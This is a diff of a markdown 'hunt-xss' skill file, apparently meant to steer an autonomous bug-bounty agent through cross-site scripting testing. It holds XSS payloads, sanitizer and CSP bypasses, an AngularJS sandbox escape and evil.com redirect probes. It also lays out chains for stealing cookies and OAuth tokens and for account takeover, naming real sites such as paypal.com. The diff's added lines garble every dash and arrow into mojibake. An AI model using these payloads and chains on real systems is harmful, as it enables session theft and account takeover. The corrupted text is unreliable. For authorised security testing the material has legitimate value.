@@ -1,17 +1,18 @@
----
+﻿---
 name: hunt-xss
-description: Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target. For markup injection that reflects raw HTML but does NOT execute JavaScript (no `<script>`/event-handler execution), see hunt-html-injection — escalate here once script execution is possible.
+cwe: [CWE-79]
+description: Hunting skill for xss vulnerabilities. Built from 174 public bug bounty reports. Use when hunting xss on any target. For markup injection that reflects raw HTML but does NOT execute JavaScript (no `<script>`/event-handler execution), see hunt-html-injection â€” escalate here once script execution is possible.
 sources: github, hackerone_public
 report_count: 174
 ---
 
 ## Autonomous Testing Priority
 
-**Verify reflection before claiming XSS — encoding is everything.**
+**Verify reflection before claiming XSS â€” encoding is everything.**
 
-Your payload must appear in the response body with angle brackets UNESCAPED. `<script>` is XSS. `&lt;script&gt;` is safe encoding — not vulnerable.
+Your payload must appear in the response body with angle brackets UNESCAPED. `<script>` is XSS. `&lt;script&gt;` is safe encoding â€” not vulnerable.
 
-**Use a UNIQUE NUMERIC CANARY in your proof payload** — e.g. `<script>alert(91234)</script>` or `"><img src=x onerror=alert(91234)>`. Pick a distinctive 4+ digit number, not `alert(1)`. Practice pages are full of *example* payloads like `alert(1)`/`alert('XSS')` in their hint text; a unique number is how you tell YOUR reflected payload apart from the page's decoy examples. Proof = your `alert(<canary>)` shows up in the response with raw, unescaped angle brackets.
+**Use a UNIQUE NUMERIC CANARY in your proof payload** â€” e.g. `<script>alert(91234)</script>` or `"><img src=x onerror=alert(91234)>`. Pick a distinctive 4+ digit number, not `alert(1)`. Practice pages are full of *example* payloads like `alert(1)`/`alert('XSS')` in their hint text; a unique number is how you tell YOUR reflected payload apart from the page's decoy examples. Proof = your `alert(<canary>)` shows up in the response with raw, unescaped angle brackets.
 
 **Try these contexts in order:**
 
@@ -34,11 +35,11 @@ Your payload must appear in the response body with angle brackets UNESCAPED. `<s
    ```
 
 **Distinguishing success from failure:**
-- **Vulnerable:** response contains `<script>alert(` unescaped — browser would execute it
-- **Filtered/safe:** response contains `&lt;script&gt;` or `&#x3C;script&#x3E;` — properly encoded
+- **Vulnerable:** response contains `<script>alert(` unescaped â€” browser would execute it
+- **Filtered/safe:** response contains `&lt;script&gt;` or `&#x3C;script&#x3E;` â€” properly encoded
 - **Blocked:** response is an error, or the reflected value is absent entirely
 
-**For stored XSS:** inject into a field that other pages display (comments, usernames, ticket titles). Then fetch the rendering page and check for unescaped payload. The payload executes when any user views that page — higher severity than reflected.
+**For stored XSS:** inject into a field that other pages display (comments, usernames, ticket titles). Then fetch the rendering page and check for unescaped payload. The payload executes when any user views that page â€” higher severity than reflected.
 
 ---
 
@@ -46,13 +47,13 @@ Your payload must appear in the response body with angle brackets UNESCAPED. `<s
 
 XSS is high-value when it combines **privileged context + persistent delivery + scope escalation**. The highest payouts come from:
 
-- **Admin panels and authenticated dashboards** (e.g., `*/admin`, `*/settings`) — attacker can hijack sessions with elevated privileges, exfiltrate tokens, or pivot to account takeover
-- **Payment/financial flows** (`paypal.com`, checkout pages, currency converters) — XSS here enables credential harvesting and financial fraud at scale
-- **Stored XSS in collaborative features** (wikis, markdown renderers, issue trackers, RDoc, labels, tags) — one payload infects every viewer, multiplying impact
-- **SSO/signin pages** (e.g., `paypal.com/signin`) — XSS here is critical because it can steal auth tokens across the entire platform
-- **Shared SaaS tenant surfaces** (`*.myshopify.com`, `api.collabs.*`) — XSS in one tenant's context can bleed across tenant boundaries
-- **Help/documentation sites** (`help.shopify.com`) — lower severity individually, but often have looser sanitization and trusted user perception
-- **SVG/file upload endpoints** — frequently bypasses CSP and sanitization simultaneously
+- **Admin panels and authenticated dashboards** (e.g., `*/admin`, `*/settings`) â€” attacker can hijack sessions with elevated privileges, exfiltrate tokens, or pivot to account takeover
+- **Payment/financial flows** (`paypal.com`, checkout pages, currency converters) â€” XSS here enables credential harvesting and financial fraud at scale
+- **Stored XSS in collaborative features** (wikis, markdown renderers, issue trackers, RDoc, labels, tags) â€” one payload infects every viewer, multiplying impact
+- **SSO/signin pages** (e.g., `paypal.com/signin`) â€” XSS here is critical because it can steal auth tokens across the entire platform
+- **Shared SaaS tenant surfaces** (`*.myshopify.com`, `api.collabs.*`) â€” XSS in one tenant's context can bleed across tenant boundaries
+- **Help/documentation sites** (`help.shopify.com`) â€” lower severity individually, but often have looser sanitization and trusted user perception
+- **SVG/file upload endpoints** â€” frequently bypasses CSP and sanitization simultaneously
 
 **Asset types that pay most:** Main product domains > Admin subdomains > API endpoints > Marketing/help sites
 
@@ -60,14 +61,14 @@ XSS is high-value when it combines **privileged context + persistent delivery + 
 
 ## OOB-Or-It-Didn't-Happen Gate (Blind / Stored XSS)
 
-For blind and stored XSS — claims require an out-of-band confirmation, the same as blind SSRF. The OOB receiver fires when the payload actually executes in a browser somewhere (an admin reviewing logs, a SOC analyst opening a ticket, an email rendering a stored payload).
+For blind and stored XSS â€” claims require an out-of-band confirmation, the same as blind SSRF. The OOB receiver fires when the payload actually executes in a browser somewhere (an admin reviewing logs, a SOC analyst opening a ticket, an email rendering a stored payload).
 
 ### What is NOT confirmation
 
-- ASP.NET request validator rejected your `<` and returned a different status code → not XSS, that's WAF noise.
-- Your payload appears in the response body URL-encoded or HTML-encoded → not XSS, that's correct output encoding.
-- The form action attribute contains your payload string as `%22onclick%3D…` → not XSS, the browser does NOT decode URL encoding inside HTML attribute values; the `%22` stays as literal `%22` in the DOM.
-- Your `<script>` tag appears in the response as `&lt;script&gt;` → not XSS, that's escaping.
+- ASP.NET request validator rejected your `<` and returned a different status code â†’ not XSS, that's WAF noise.
+- Your payload appears in the response body URL-encoded or HTML-encoded â†’ not XSS, that's correct output encoding.
+- The form action attribute contains your payload string as `%22onclick%3Dâ€¦` â†’ not XSS, the browser does NOT decode URL encoding inside HTML attribute values; the `%22` stays as literal `%22` in the DOM.
+- Your `<script>` tag appears in the response as `&lt;script&gt;` â†’ not XSS, that's escaping.
 
 ### What IS confirmation
 
@@ -146,31 +147,31 @@ $(location
 
 ## Step-by-Step Hunting Methodology
 
-1. **Map all reflection points** — Spider the target and identify every place user input appears in HTML output. Prioritize: URL parameters, form fields, HTTP headers (User-Agent, Referer), file upload names/contents, and API response fields rendered in UI.
+1. **Map all reflection points** â€” Spider the target and identify every place user input appears in HTML output. Prioritize: URL parameters, form fields, HTTP headers (User-Agent, Referer), file upload names/contents, and API response fields rendered in UI.
 
-2. **Classify by type** — Determine if each reflection is Reflected (URL param → response), Stored (database → later rendering), or DOM-based (JS reads URL/storage → DOM sink). Each requires different payload delivery.
+2. **Classify by type** â€” Determine if each reflection is Reflected (URL param â†’ response), Stored (database â†’ later rendering), or DOM-based (JS reads URL/storage â†’ DOM sink). Each requires different payload delivery.
 
-3. **Probe sanitizer behavior** — Send harmless canary strings first: `aaa"bbb'ccc<ddd` to determine which characters are escaped. Observe if output is in HTML context, attribute context, JS context, or URL context.
+3. **Probe sanitizer behavior** â€” Send harmless canary strings first: `aaa"bbb'ccc<ddd` to determine which characters are escaped. Observe if output is in HTML context, attribute context, JS context, or URL context.
 
-   **Marker Discipline:** When choosing canary strings, they MUST be unique random alphanumeric strings (8+ chars, no English words, no protocol keywords). Bad markers: `test`, `marker`, `evil`, `attacker`, `payload`, `javascript`, `script`. Good markers: `cpmark987abc`, `x4hd2k9pq`, `__ZZ_MARKER_<random>_ZZ__`. Before claiming reflection, search the baseline (no-marker) response for the marker — if it appears naturally in the page (e.g., the word `javascript` is in every page's help-link hrefs), it's a false-positive trap and you need a different marker. This single check catches 80% of false-positive reflection reports.
+   **Marker Discipline:** When choosing canary strings, they MUST be unique random alphanumeric strings (8+ chars, no English words, no protocol keywords). Bad markers: `test`, `marker`, `evil`, `attacker`, `payload`, `javascript`, `script`. Good markers: `cpmark987abc`, `x4hd2k9pq`, `__ZZ_MARKER_<random>_ZZ__`. Before claiming reflection, search the baseline (no-marker) response for the marker â€” if it appears naturally in the page (e.g., the word `javascript` is in every page's help-link hrefs), it's a false-positive trap and you need a different marker. This single check catches 80% of false-positive reflection reports.
 
-4. **Test allowlisted tag combinations** — If a sanitizer is in use, probe for dangerous tag combos: `<math>+<style>`, `<svg>+<style>`, `<iframe srcdoc>`, `<style>` with expressions.
+4. **Test allowlisted tag combinations** â€” If a sanitizer is in use, probe for dangerous tag combos: `<math>+<style>`, `<svg>+<style>`, `<iframe srcdoc>`, `<style>` with expressions.
 
-5. **Hunt SVG and file upload vectors** — Upload SVG files containing `<script>` tags. Check Content-Type response header. Test if CSP applies to SVG responses separately.
+5. **Hunt SVG and file upload vectors** â€” Upload SVG files containing `<script>` tags. Check Content-Type response header. Test if CSP applies to SVG responses separately.
 
-6. **Test markdown/documentation renderers** — In wiki, README, or doc fields, try: `[text](javascript:alert(1))`, inline HTML injection, Kroki/Mermaid payloads, RDoc `link:javascript:` syntax.
+6. **Test markdown/documentation renderers** â€” In wiki, README, or doc fields, try: `[text](javascript:alert(1))`, inline HTML injection, Kroki/Mermaid payloads, RDoc `link:javascript:` syntax.
 
-7. **Check redirect parameters** — Test `?redirect=javascript:alert(1)` and `?return_url=//evil.com` — look for single-click XSS via improper redirect sanitization.
+7. **Check redirect parameters** â€” Test `?redirect=javascript:alert(1)` and `?return_url=//evil.com` â€” look for single-click XSS via improper redirect sanitization.
 
-8. **Probe UTM and analytics parameters** — `utm_source`, `utm_medium`, `utm_campaign` are often reflected without sanitization on marketing pages.
+8. **Probe UTM and analytics parameters** â€” `utm_source`, `utm_medium`, `utm_campaign` are often reflected without sanitization on marketing pages.
 
-9. **Test CSP bypass opportunities** — If CSP is present, look for: JSONP endpoints on allowed domains, `unsafe-inline` in style-src, SVG that bypasses script-src, script gadgets on whitelisted CDNs.
+9. **Test CSP bypass opportunities** â€” If CSP is present, look for: JSONP endpoints on allowed domains, `unsafe-inline` in style-src, SVG that bypasses script-src, script gadgets on whitelisted CDNs.
 
-10. **Attempt stored XSS in profile/metadata fields** — Username, bio, tag names, label colors, organization names — these render in many contexts and often have weaker validation.
+10. **Attempt stored XSS in profile/metadata fields** â€” Username, bio, tag names, label colors, organization names â€” these render in many contexts and often have weaker validation.
 
-11. **Check cache poisoning** — Test if reflected XSS payloads can be cached and served to other users (especially on CDN-fronted pages), transforming reflected XSS into stored-equivalent.
+11. **Check cache poisoning** â€” Test if reflected XSS payloads can be cached and served to other users (especially on CDN-fronted pages), transforming reflected XSS into stored-equivalent.
 
-12. **Validate in target browser** — Always confirm in a real browser before reporting. Many payloads echo back in Burp but fail to execute in a real browser due to CSP, output encoding, framework auto-escaping, context mismatch, WAF normalization, or browser HTML-parsing differences. (Note: Chrome's XSS Auditor was removed in Chrome 78 / Oct 2019 and no shipping browser has one — never attribute a failed PoC to an "XSS auditor".)
+12. **Validate in target browser** â€” Always confirm in a real browser before reporting. Many payloads echo back in Burp but fail to execute in a real browser due to CSP, output encoding, framework auto-escaping, context mismatch, WAF normalization, or browser HTML-parsing differences. (Note: Chrome's XSS Auditor was removed in Chrome 78 / Oct 2019 and no shipping browser has one â€” never attribute a failed PoC to an "XSS auditor".)
 
 ---
 
@@ -181,7 +182,7 @@ $(location
 aaa"bbb'ccc<ddd>eee`fff
 ```
 
-**Reflected XSS — URL parameter baseline:**
+**Reflected XSS â€” URL parameter baseline:**
 ```
 ?q=<script>alert(document.domain)</script>
 ?q="><script>alert(1)</script>
@@ -203,12 +204,12 @@ aaa"bbb'ccc<ddd>eee`fff
 </svg>
 ```
 
-**Sanitizer bypass — math+style combo:**
+**Sanitizer bypass â€” math+style combo:**
 ```html
 <math><style><img src=x onerror=alert(1)></style></math>
 ```
 
-**Sanitizer bypass — svg+style combo:**
+**Sanitizer bypass â€” svg+style combo:**
 ```html
 <svg><style><img src=x onerror=alert(1)></style></svg>
 ```
@@ -264,25 +265,25 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 
 ## Common Root Causes
 
-1. **Trusting `html_safe` in Rails** — Developers mark strings as safe after partial sanitization, or chain `.html_safe` on user-supplied data without full sanitization.
+1. **Trusting `html_safe` in Rails** â€” Developers mark strings as safe after partial sanitization, or chain `.html_safe` on user-supplied data without full sanitization.
 
-2. **Allowlist sanitizers with dangerous tag combinations** — Allowing `style` alongside `math` or `svg` creates mXSS (mutation XSS) opportunities even when individual tags seem harmless.
+2. **Allowlist sanitizers with dangerous tag combinations** â€” Allowing `style` alongside `math` or `svg` creates mXSS (mutation XSS) opportunities even when individual tags seem harmless.
 
-3. **Third-party rendering pipelines** — Markdown-to-HTML pipelines (Banzai, Kramdown, Kroki) introduce XSS when diagram/rendering engines aren't sandboxed and output isn't re-sanitized.
+3. **Third-party rendering pipelines** â€” Markdown-to-HTML pipelines (Banzai, Kramdown, Kroki) introduce XSS when diagram/rendering engines aren't sandboxed and output isn't re-sanitized.
 
-4. **Reflecting URL parameters without encoding** — UTM params, redirect URLs, and search terms are reflected in page HTML or JS without proper HTML-encoding, especially on marketing/help pages that are treated as lower-security.
+4. **Reflecting URL parameters without encoding** â€” UTM params, redirect URLs, and search terms are reflected in page HTML or JS without proper HTML-encoding, especially on marketing/help pages that are treated as lower-security.
 
-5. **SVG treated as non-script content** — Developers apply CSP to HTML responses but forget that `image/svg+xml` responses can execute JavaScript and often aren't covered by the same CSP header.
+5. **SVG treated as non-script content** â€” Developers apply CSP to HTML responses but forget that `image/svg+xml` responses can execute JavaScript and often aren't covered by the same CSP header.
 
-6. **Incomplete sanitizer patches** — CVE-patched sanitizers are bypassed by slight variations (e.g., CVE-2022-32209's incomplete fix demonstrates that sanitizer logic is difficult to get right, creating bypass chains).
+6. **Incomplete sanitizer patches** â€” CVE-patched sanitizers are bypassed by slight variations (e.g., CVE-2022-32209's incomplete fix demonstrates that sanitizer logic is difficult to get right, creating bypass chains).
 
-7. **`javascript:` scheme not blocked in href/src** — Link renderers (RDoc, Markdown) fail to block `javascript:` URLs in href attributes, treating them as valid external links.
+7. **`javascript:` scheme not blocked in href/src** â€” Link renderers (RDoc, Markdown) fail to block `javascript:` URLs in href attributes, treating them as valid external links.
 
-8. **Cache layers storing authenticated user input** — CDN or reverse proxy caches store responses containing user-controlled XSS payloads, serving them to subsequent unauthenticated users.
+8. **Cache layers storing authenticated user input** â€” CDN or reverse proxy caches store responses containing user-controlled XSS payloads, serving them to subsequent unauthenticated users.
 
-9. **File upload without Content-Type enforcement** — Accepting SVG or HTML files and serving them without forcing `Content-Disposition: attachment` or overriding Content-Type.
+9. **File upload without Content-Type enforcement** â€” Accepting SVG or HTML files and serving them without forcing `Content-Disposition: attachment` or overriding Content-Type.
 
-10. **Translation helper XSS** — Rails `translate`/`t()` helper marks translation strings as HTML-safe and interpolates user input, enabling injection through locale keys.
+10. **Translation helper XSS** â€” Rails `translate`/`t()` helper marks translation strings as HTML-safe and interpolates user input, enabling injection through locale keys.
 
 ---
 
@@ -306,7 +307,7 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 ```html
 <!-- Case variation -->
 <ScRiPt>alert(1)</ScRiPt>
-<!-- Null bytes (legacy/weak — null bytes rarely survive modern HTTP/HTML parsing; low success, don't rely on it) -->
+<!-- Null bytes (legacy/weak â€” null bytes rarely survive modern HTTP/HTML parsing; low success, don't rely on it) -->
 <scr\x00ipt>alert(1)</scr\x00ipt>
 <!-- Tag breaking -->
 <svg/onload=alert(1)>
@@ -335,15 +336,15 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 ```
 
 **AngularJS client-side template injection (CSTI) & sandbox escapes:**
-- *Detect:* the page uses AngularJS (look for `ng-app`/`ng-controller` attributes, `angular.js`/`angular.min.js`, or `{{ }}` interpolation). Probe a reflected param with `{{7*7}}` — if it renders `49` (not the literal text), the value is evaluated as an Angular expression. Always drive the `browser` tool so the expression actually evaluates.
+- *Detect:* the page uses AngularJS (look for `ng-app`/`ng-controller` attributes, `angular.js`/`angular.min.js`, or `{{ }}` interpolation). Probe a reflected param with `{{7*7}}` â€” if it renders `49` (not the literal text), the value is evaluated as an Angular expression. Always drive the `browser` tool so the expression actually evaluates.
 - *Execute JS by escaping the sandbox* (technique depends on the AngularJS version):
   - Common: `{{constructor.constructor('alert(1)')()}}` or `{{$eval.constructor('alert(1)')()}}`.
-  - **Hard variant — `$eval` unavailable AND string literals disallowed:** overwrite `String.prototype.charAt` (this disables the sandbox's per-character string checks), then use the `orderBy` filter with `String.fromCharCode` to build your JS with no quotes at all. Payload structure (fill in the placeholders yourself):
+  - **Hard variant â€” `$eval` unavailable AND string literals disallowed:** overwrite `String.prototype.charAt` (this disables the sandbox's per-character string checks), then use the `orderBy` filter with `String.fromCharCode` to build your JS with no quotes at all. Payload structure (fill in the placeholders yourself):
     ```
     ?PARAM=1&toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(CODES)=1
     ```
     - `PARAM` = the reflected parameter you found.
-    - `CODES` = the comma-separated character codes of the JavaScript you want to run — **compute these yourself** (e.g. encode `x=alert(1)` by converting each character to its char code). `toString()` produces a string without quotes; `[].join` replaces `charAt`; `orderBy` invokes the filter; `fromCharCode(CODES)` rebuilds your payload from the codes.
+    - `CODES` = the comma-separated character codes of the JavaScript you want to run â€” **compute these yourself** (e.g. encode `x=alert(1)` by converting each character to its char code). `toString()` produces a string without quotes; `[].join` replaces `charAt`; `orderBy` invokes the filter; `fromCharCode(CODES)` rebuilds your payload from the codes.
 - Applies to **legacy AngularJS (<1.6)** only; modern frameworks (Angular 2+, React, Vue) are not affected.
 
 ---
@@ -353,7 +354,7 @@ curl -sk "https://target.com/page" | grep -i "evil.com"
 Before writing the report, answer all three:
 
 1. **What can the attacker DO right now?**
-   The attacker must demonstrate a concrete action: execute JavaScript in victim's browser session on the target domain, steal session cookies/tokens, perform actions as the victim, or exfiltrate sensitive data. "Alert box appears" is not sufficient — state what the alert box *represents* in terms of access (e.g., "I can read `document.cookie` which contains the auth token used for all admin API calls").
+   The attacker must demonstrate a concrete action: execute JavaScript in victim's browser session on the target domain, steal session cookies/tokens, perform actions as the victim, or exfiltrate sensitive data. "Alert box appears" is not sufficient â€” state what the alert box *represents* in terms of access (e.g., "I can read `document.cookie` which contains the auth token used for all admin API calls").
 
 2. **What does the victim LOSE?**
    The victim must lose something real: session control (account takeover), sensitive data (cookies, CSRF tokens, PII), money (financial action performed without consent), or trust (credential phishing via DOM manipulation). If the victim is an unauthenticated user on a public page with no session, quantify what *that* user's browser is exposed to.
@@ -365,67 +366,67 @@ Before writing the report, answer all three:
 
 ## Real Impact Examples
 
-**Scenario 1 — Stored XSS via Cache Poisoning on Sign-In Page**
-An attacker discovered that a major payment platform's sign-in page reflected user-controlled input and was cached by the CDN layer. By sending a crafted request that poisoned the cache, the attacker transformed a reflected XSS into a stored-equivalent that fired for every user visiting the login page. Impact: mass credential harvesting at scale — every user who visited the sign-in page would have their credentials captured. The bypassed CSP made remediation require both code fixes and cache purging.
+**Scenario 1 â€” Stored XSS via Cache Poisoning on Sign-In Page**
+An attacker discovered that a major payment platform's sign-in page reflected user-controlled input and was cached by the CDN layer. By sending a crafted request that poisoned the cache, the attacker transformed a reflected XSS into a stored-equivalent that fired for every user visiting the login page. Impact: mass credential harvesting at scale â€” every user who visited the sign-in page would have their credentials captured. The bypassed CSP made remediation require both code fixes and cache purging.
 
-**Scenario 2 — Stored XSS via Diagram Rendering in Wiki**
-A developer platform's wiki feature integrated a third-party diagram rendering service (Kroki). An attacker crafted a malicious diagram payload that, when rendered, executed arbitrary JavaScript in the context of any user viewing the wiki page. Because wikis are shared across team members including project owners and admins, the payload could silently exfiltrate OAuth tokens and perform administrative actions on behalf of every viewer — effectively achieving organization-level account takeover from a single stored payload.
+**Scenario 2 â€” Stored XSS via Diagram Rendering in Wiki**
+A developer platform's wiki feature integrated a third-party diagram rendering service (Kroki). An attacker crafted a malicious diagram payload that, when rendered, executed arbitrary JavaScript in the context of any user viewing the wiki page. Because wikis are shared across team members including project owners and admins, the payload could silently exfiltrate OAuth tokens and perform administrative actions on behalf of every viewer â€” effectively achieving organization-level account takeover from a single stored payload.
 
-**Scenario 3 — Sanitizer Bypass via Label Color Field with CSP Bypass**
+**Scenario 3 â€” Sanitizer Bypass via Label Color Field with CSP Bypass**
 A project management platform patched an XSS vulnerability in label color fields but the fix was incomplete. A researcher found that by combining the `style` tag allowlist with specific tag nesting (`svg>style`), the sanitizer's output mutated when parsed by the browser, executing injected JavaScript. The payload also bypassed the platform's Content Security Policy because the injection occurred in an allowlisted inline style context. Impact: any user with label-creation permissions (often all project members) could inject persistent XSS that triggered for every project visitor, enabling cross-user session theft within the same project namespace.
 
 ---
 
 ## Chains & Compositions (Senior Hunting)
 
-XSS as a standalone finding gets paid at Low-Medium on mature programs. Real payouts cluster around chains that convert JS execution into account takeover, mass-victim impact, CSP bypass, or token exfil. The composition skill is *"what does my XSS unlock once it executes?"* — and the answer is always something beyond `alert(1)`.
+XSS as a standalone finding gets paid at Low-Medium on mature programs. Real payouts cluster around chains that convert JS execution into account takeover, mass-victim impact, CSP bypass, or token exfil. The composition skill is *"what does my XSS unlock once it executes?"* â€” and the answer is always something beyond `alert(1)`.
 
-### Chain 1 — Reflected XSS + Cache Poisoning → Persistent Stored XSS at CDN Scale (Kettle-class)
+### Chain 1 â€” Reflected XSS + Cache Poisoning â†’ Persistent Stored XSS at CDN Scale (Kettle-class)
 
-- **A.** Identify a reflected XSS where the vulnerable input lands in the response body and the response is cacheable (`Cache-Control: public, max-age=…`).
-- **B.** Identify an unkeyed input that influences the cached body — typically `X-Forwarded-Host`, `X-Original-URL`, an unkeyed cookie, or a parameter stripped from the cache key but reflected in the body.
+- **A.** Identify a reflected XSS where the vulnerable input lands in the response body and the response is cacheable (`Cache-Control: public, max-age=â€¦`).
+- **B.** Identify an unkeyed input that influences the cached body â€” typically `X-Forwarded-Host`, `X-Original-URL`, an unkeyed cookie, or a parameter stripped from the cache key but reflected in the body.
 - **C.** Send a single request with the XSS payload via the unkeyed input. Cache stores the poisoned response. Every subsequent CDN-edge visitor receives it for the full TTL.
 - **Impact:** Self-inflicted reflected XSS becomes persistent stored XSS affecting every visitor in the affected geo until cache expires. No per-victim interaction required.
-- **Real shape:** Glassdoor reflected→stored XSS via cache poisoning, H1 #1424094 (2021-2022); Kettle "Practical Web Cache Poisoning" research. Cross-refs `hunt-cache-poison` Disclosed Report Citation #4.
+- **Real shape:** Glassdoor reflectedâ†’stored XSS via cache poisoning, H1 #1424094 (2021-2022); Kettle "Practical Web Cache Poisoning" research. Cross-refs `hunt-cache-poison` Disclosed Report Citation #4.
 
-### Chain 2 — Self-XSS + CSRF Trigger → Effective Stored XSS → ATO
+### Chain 2 â€” Self-XSS + CSRF Trigger â†’ Effective Stored XSS â†’ ATO
 
-- **A.** Confirm self-XSS in a profile field (`bio`, `display_name`, `signature`) — payload only executes when the same logged-in user views their own profile.
+- **A.** Confirm self-XSS in a profile field (`bio`, `display_name`, `signature`) â€” payload only executes when the same logged-in user views their own profile.
 - **B.** Find a CSRF-vulnerable endpoint that mutates that field (no anti-CSRF token, or `text/plain` enctype bypass).
-- **C.** Craft attacker-hosted page that submits the CSRF form setting `bio` to the XSS payload. Victim visits attacker page → CSRF fires → victim's profile updated → victim's next visit to their own profile executes attacker JS.
-- **Impact:** Self-XSS that "doesn't pay" becomes ATO. The payload runs in the victim's authenticated session — extract cookie, force email change via XHR, password reset → full ATO.
+- **C.** Craft attacker-hosted page that submits the CSRF form setting `bio` to the XSS payload. Victim visits attacker page â†’ CSRF fires â†’ victim's profile updated â†’ victim's next visit to their own profile executes attacker JS.
+- **Impact:** Self-XSS that "doesn't pay" becomes ATO. The payload runs in the victim's authenticated session â€” extract cookie, force email change via XHR, password reset â†’ full ATO.
 - **Real shape:** Multiple H1 disclosures 2019-2023 across social platforms. Cross-refs `hunt-csrf` step 7 (form-based CSRF on profile mutation).
 
-### Chain 3 — DOM XSS on /signin or /oauth Callback → Fragment Token Capture → ATO
+### Chain 3 â€” DOM XSS on /signin or /oauth Callback â†’ Fragment Token Capture â†’ ATO
 
-- **A.** Find DOM XSS on a `/signin`, `/oauth/callback`, or `/auth/return` page — typically `document.location.hash` parsed into the DOM without escaping.
+- **A.** Find DOM XSS on a `/signin`, `/oauth/callback`, or `/auth/return` page â€” typically `document.location.hash` parsed into the DOM without escaping.
 - **B.** OAuth-implicit-flow callbacks frequently land tokens in the URL fragment (`#access_token=...`). The fragment is NOT sent to the server; only the browser sees it.
 - **C.** XSS payload reads `document.location.hash`, base64-encodes it, exfils via `Image()` to attacker domain. Attacker now holds the OAuth access token.
 - **Impact:** Cross-platform ATO. The access token typically grants API scope to Facebook/Google/Microsoft user data; some implementations use the token directly as the session.
-- **Real shape:** Detectify "Dirty Dancing" multi-vendor OAuth token leakage (F. Rosén, 2022); Zoom OAuth chained ATO $15,000 (H1 / Harel Security, 2024). Cross-refs `hunt-oauth` Disclosed Report Citation #19 and #20.
+- **Real shape:** Detectify "Dirty Dancing" multi-vendor OAuth token leakage (F. RosÃ©n, 2022); Zoom OAuth chained ATO $15,000 (H1 / Harel Security, 2024). Cross-refs `hunt-oauth` Disclosed Report Citation #19 and #20.
 
-### Chain 4 — SVG Upload XSS + CSP Bypass → JS Execution on Trusted Origin → Cookie/Token Theft
+### Chain 4 â€” SVG Upload XSS + CSP Bypass â†’ JS Execution on Trusted Origin â†’ Cookie/Token Theft
 
-- **A.** Identify a file-upload feature that accepts `image/svg+xml`. SVG files are XML and can contain `<script>` tags — many sanitisers process PNG/JPG but pass SVG through unmodified.
+- **A.** Identify a file-upload feature that accepts `image/svg+xml`. SVG files are XML and can contain `<script>` tags â€” many sanitisers process PNG/JPG but pass SVG through unmodified.
 - **B.** CSP frequently applies to HTML responses but NOT to `image/svg+xml` responses. The SVG executes JS in the context of whichever origin serves it.
 - **C.** If the SVG is served same-origin (common when uploads go to `target.com/uploads/<sha>.svg`), the executing JS has full session-cookie access and can call any same-origin API.
-- **Impact:** Stored XSS on the trusted origin without going through any reflected/stored content vector — bypasses CSP entirely; pulls session cookies, calls password-change endpoints, ATO.
+- **Impact:** Stored XSS on the trusted origin without going through any reflected/stored content vector â€” bypasses CSP entirely; pulls session cookies, calls password-change endpoints, ATO.
 - **Real shape:** Multiple disclosed cases across SaaS uploaders; cross-refs `hunt-file-upload` SVG section and `hunt-xxe` Disclosed Report Citation #3 and #4 (Zivver/Lab45 SVG-upload chains).
 
-### Chain 5 — postMessage XSS + Origin Check Bypass → Cross-Origin Token Exfil → ATO
+### Chain 5 â€” postMessage XSS + Origin Check Bypass â†’ Cross-Origin Token Exfil â†’ ATO
 
 - **A.** Identify a `window.addEventListener('message', handler)` where `handler` does NOT check `event.origin` (or checks it with a `indexOf`/`endsWith` that fails on `target.com.attacker.com`).
 - **B.** Attacker page opens `target.com` in a popup or iframe. Once loaded, sends a `postMessage` payload that the handler evals, processes as XSS, or uses to extract `document.cookie`.
 - **C.** Handler executes in `target.com` context; response is `postMessage`'d back to attacker page via `event.source.postMessage(stolenData, '*')`.
-- **Impact:** Cross-origin JS execution and exfil with no CSP violation — `postMessage` is a legitimate cross-origin channel; CSP doesn't gate it. Token theft / session hijack.
+- **Impact:** Cross-origin JS execution and exfil with no CSP violation â€” `postMessage` is a legitimate cross-origin channel; CSP doesn't gate it. Token theft / session hijack.
 - **Real shape:** Detectify "Dirty Dancing" multi-vendor postMessage gadgets (2022); Zoom OAuth + postMessage chain (2024). Cross-refs `hunt-oauth` Disclosed Report Citation #19, #20.
 
-### Chain 6 — Markdown/Wiki XSS + Privileged Viewer → Cross-Privilege Stored XSS
+### Chain 6 â€” Markdown/Wiki XSS + Privileged Viewer â†’ Cross-Privilege Stored XSS
 
-- **A.** Stored XSS in a collaborative content field (wiki page, issue comment, customer ticket, support reply) — payload survives Markdown rendering due to insufficient allowlist on `<style>`, `<math>`, `<svg>`, or attribute filters.
+- **A.** Stored XSS in a collaborative content field (wiki page, issue comment, customer ticket, support reply) â€” payload survives Markdown rendering due to insufficient allowlist on `<style>`, `<math>`, `<svg>`, or attribute filters.
 - **B.** The collaborative content is viewed by a privileged user (admin, support agent with elevated permissions, project maintainer).
-- **C.** Privileged viewer's session executes the payload in their authenticated context — XHR to admin-only endpoints, role-change of attacker, secret exfil from admin-only panels.
-- **Impact:** Privilege escalation from low-priv user to admin via stored XSS — attacker promotes themselves on the privileged user's behalf.
+- **C.** Privileged viewer's session executes the payload in their authenticated context â€” XHR to admin-only endpoints, role-change of attacker, secret exfil from admin-only panels.
+- **Impact:** Privilege escalation from low-priv user to admin via stored XSS â€” attacker promotes themselves on the privileged user's behalf.
 - **Real shape:** GitLab/Jira/Confluence markdown-XSS-to-admin-priv-esc class; common payout pattern is High (privilege escalation severity bump over standalone stored XSS).
 
 ### Operator-level pattern
@@ -433,18 +434,18 @@ XSS as a standalone finding gets paid at Low-Medium on mature programs. Real pay
 When you confirm XSS at A, immediately ask: what state-changing endpoint or token store does this JS now have access to? *Where does the payload run, and who sees it?* The chain payout is 5-20x the standalone XSS payout. Discipline gate before submission: do not file XSS as "Critical" without demonstrating the terminal impact (ATO / token exfil / privilege escalation); file as Medium otherwise.
 
 Cross-references:
-- `hunt-cache-poison` — Chain 1
-- `hunt-csrf` — Chain 2
-- `hunt-oauth` — Chains 3, 5
-- `hunt-file-upload` / `hunt-xxe` — Chain 4
-- `hunt-ato` — terminal impact for Chains 2, 3, 4, 5
+- `hunt-cache-poison` â€” Chain 1
+- `hunt-csrf` â€” Chain 2
+- `hunt-oauth` â€” Chains 3, 5
+- `hunt-file-upload` / `hunt-xxe` â€” Chain 4
+- `hunt-ato` â€” terminal impact for Chains 2, 3, 4, 5
 
 ---
 
 ## Related Skills & Chains
 
